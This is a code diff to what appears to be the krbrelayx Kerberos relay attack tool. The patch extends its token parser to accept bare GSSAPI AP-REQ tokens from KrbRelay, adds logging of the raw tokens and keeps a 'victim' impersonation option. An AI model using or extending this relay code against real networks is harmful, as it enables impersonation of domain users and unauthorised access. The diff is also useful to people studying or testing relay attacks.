@@ -24,33 +24,49 @@ from impacket.krb5.kerberosv5 import getKerberosTGS
 from Cryptodome.Hash import HMAC, MD4
 
 def get_auth_data(token, options):
-    # Do we have a Krb ticket?
-    blob = decoder.decode(token, asn1Spec=GSSAPIHeader_SPNEGO_Init())[0]
-    data = blob['innerContextToken']['negTokenInit']['mechToken']
-    try:
-        payload = decoder.decode(data, asn1Spec=GSSAPIHeader_KRB5_AP_REQ())[0]
-    except PyAsn1Error:
-        raise Exception('Error obtaining Kerberos data')
-    # If so, assume all is fine and we can just pass this on to the legit server
-    # we just need to get the correct target name
-    apreq = payload['apReq']
+    LOG.debug("Raw token head: %s", token.hex() if isinstance(token, (bytes, bytearray)) else token)
 
-    # Get ticket data
+    if not isinstance(token, bytes):
+        token = bytes(token)
+
+    apreq = None
+    krbauth = token
+
+    # Standard krbrelayx input: SPNEGO NegTokenInit wrapping an RFC1964 GSSAPI
+    # Kerberos AP-REQ (SMB and most HTTP clients).
+    try:
+        blob = decoder.decode(token, asn1Spec=GSSAPIHeader_SPNEGO_Init())[0]
+        data = blob['innerContextToken']['negTokenInit']['mechToken']
+        payload = decoder.decode(data, asn1Spec=GSSAPIHeader_KRB5_AP_REQ())[0]
+        apreq = payload['apReq']
+    except Exception:
+        # KrbRelay sends the RFC1964 GSSAPI Kerberos token directly, with no
+        # SPNEGO layer:
+        #   60 ... 06 09 2a864886f712010202 01 00 6e <AP-REQ>
+        try:
+            payload = decoder.decode(token, asn1Spec=GSSAPIHeader_KRB5_AP_REQ())[0]
+            apreq = payload['apReq']
+        except Exception as e:
+            LOG.error("Failed to decode Kerberos AP-REQ, head=%s, error=%s",
+                      token[:10].hex(), e)
+            raise
+
+    LOG.debug("Forwarding krbauth unchanged (%d bytes, head=%s)",
+              len(krbauth), krbauth[:16].hex())
+
     domain = str(apreq['ticket']['realm']).lower()
-    # Assume this is NT_SRV_INST with 2 labels (not sure this is always the case)
     sname = '/'.join([str(item) for item in apreq['ticket']['sname']['name-string']])
 
-    # We dont actually know the client name, either use unknown$ or use the user specified
-    if options.victim:
+    if getattr(options, "victim", None):
         username = options.victim
     else:
         username = f"unknown{random.randint(0, 10000):04d}$"
     return {
         "domain": domain,
         "username": username,
-        "krbauth": token,
+        "krbauth": krbauth,
         "service": sname,
-        "apreq": apreq
+        "apreq": apreq,
     }
 
 def get_kerberos_loot(token, options):
